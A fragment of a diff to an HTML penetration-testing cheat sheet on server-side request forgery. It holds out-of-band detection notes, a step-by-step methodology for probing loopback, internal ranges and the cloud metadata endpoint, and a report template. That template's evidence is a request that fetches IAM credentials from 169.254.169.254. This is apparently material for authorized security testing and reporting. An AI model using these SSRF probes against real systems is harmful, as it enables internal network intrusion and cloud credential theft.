+let res = copyTextToClipboard(`# Burp Collaborator — generate a payload URL\n# Insert into SSRF parameter — if Collaborator receives a request,\n# the parameter is being fetched server-side\n\n# Interactsh (open source Collaborator alternative)\n# https://github.com/projectdiscovery/interactsh\ninteractsh-client                    # generates *.oast.fun domain\nGET /fetch?url=http://<id>.oast.fun  # if DNS/HTTP hit received = SSRF confirmed\n\n# Time-based detection\n# Open port → faster response\n# Closed port → connection refused immediately\n# Filtered/no route → timeout (much slower)\n# Measure response times to infer internal network state\n`);copyBtnbtn_0c870d5d1f854880af5dd649e0e2b718.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_0c870d5d1f854880af5dd649e0e2b718.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1258,15 +1240,15 @@ let res = copyTextToClipboard(`# Burp Collaborator — generate a payload URL\n#
 </div></div>
 </div>
 </div>
-<div id="outline-container-org2d5da9f" class="outline-2">
-<h2 id="org2d5da9f">6. Testing Methodology</h2>
-<div class="outline-text-2" id="text-org2d5da9f">
+<div id="outline-container-org89ae20a" class="outline-2">
+<h2 id="org89ae20a">6. Testing Methodology</h2>
+<div class="outline-text-2" id="text-org89ae20a">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_68062eeb0e754ed5bfde7a92a390cbbe>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_93bb9c39f90a4429b3fc27c923db75b5>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_68062eeb0e754ed5bfde7a92a390cbbe=document.querySelector('button[name=btn_68062eeb0e754ed5bfde7a92a390cbbe]');
-copyBtnbtn_68062eeb0e754ed5bfde7a92a390cbbe.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`1. Map all parameters that accept URLs, hostnames, or IPs\n2. Test with http://127.0.0.1 — confirm basic SSRF\n3. Test cloud metadata endpoint (169.254.169.254)\n4. Probe common internal ports on 127.0.0.1 and RFC1918 ranges\n5. Attempt alternative URL schemes: file://, gopher://, dict://\n6. If blocked: work through bypass list in section 3\n7. If no response returned: use Burp Collaborator / Interactsh\n8. Check whether any allow-listed/approved hostname resolves to\n loopback or an internal range — if so, treat it as a direct\n path to any IP-gated internal route, not just a narrower SSRF\n9. Document the request, response, and impact for the report\n`);copyBtnbtn_68062eeb0e754ed5bfde7a92a390cbbe.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_68062eeb0e754ed5bfde7a92a390cbbe.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_93bb9c39f90a4429b3fc27c923db75b5=document.querySelector('button[name=btn_93bb9c39f90a4429b3fc27c923db75b5]');
+copyBtnbtn_93bb9c39f90a4429b3fc27c923db75b5.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`1. Map all parameters that accept URLs, hostnames, or IPs\n2. Test with http://127.0.0.1 — confirm basic SSRF\n3. Test cloud metadata endpoint (169.254.169.254)\n4. Probe common internal ports on 127.0.0.1 and RFC1918 ranges\n5. Attempt alternative URL schemes: file://, gopher://, dict://\n6. If blocked: work through bypass list in section 3\n7. If no response returned: use Burp Collaborator / Interactsh\n8. Check whether any allow-listed/approved hostname resolves to\n loopback or an internal range — if so, treat it as a direct\n path to any IP-gated internal route, not just a narrower SSRF\n9. Document the request, response, and impact for the report\n`);copyBtnbtn_93bb9c39f90a4429b3fc27c923db75b5.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_93bb9c39f90a4429b3fc27c923db75b5.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1285,9 +1267,9 @@ let res = copyTextToClipboard(`1. Map all parameters that accept URLs, hostnames
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgc9c7318" class="outline-2">
-<h2 id="orgc9c7318">7. Reporting Template</h2>
-<div class="outline-text-2" id="text-orgc9c7318">
+<div id="outline-container-org8ecfab1" class="outline-2">
+<h2 id="org8ecfab1">7. Reporting Template</h2>
+<div class="outline-text-2" id="text-org8ecfab1">
 <p>
 <b>Classification:</b> Server-Side Request Forgery (SSRF)
 </p>
@@ -1308,7 +1290,7 @@ services or cloud metadata endpoints not accessible externally.
 <p>
 <b>Evidence:</b>
 </p>
-<pre class="example" id="org0bc642a">
+<pre class="example" id="orgb097541">
 GET /fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/ec2-role HTTP/1.1
 Host: target.com
 
@@ -1329,9 +1311,9 @@ from making arbitrary outbound connections</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-orgaf3f310" class="outline-2">
-<h2 id="orgaf3f310">Tips</h2>
-<div class="outline-text-2" id="text-orgaf3f310">
+<div id="outline-container-org1529e20" class="outline-2">
+<h2 id="org1529e20">Tips</h2>
+<div class="outline-text-2" id="text-org1529e20">
 <ul class="org-ul">
 <li>Always test 169.254.169.254 on any SSRF — cloud credential
 theft is the highest-impact outcome and takes one request</li>
@@ -1349,20 +1331,6 @@ the server ultimately accesses</li>
 </div>
 </div>
 <div id="postamble" class="status">
-<div id='generated-footer' class='generated'><footer>
- <nav>
-<div class='separator'></div>
-<a class='nav-author'href='https://gregoryhugaerts.github.io' >
-gregoryhugaerts.github.io
-</a>
-<input id='nav-toggle-bot' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-bot'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-</ul>
-</nav>
-</footer>
-</div>
 <script type="text/javascript">
 <!--/*--><![CDATA[/*><!--*/
 if (!document.cookie.split('; ').find(r => r.startsWith('mode'))) {
@@ -1370,7 +1338,6 @@ document.cookie = 'mode=dark'
 }
 document.cookie = 'light=modus-operandi-tinted'
 document.cookie = 'dark=modus-vivendi-tinted'
-document.cookie = 'options=collapsing:t__src-lang:t';
 /*
 ;; nice-org-html.js
 ;;==============================================================================
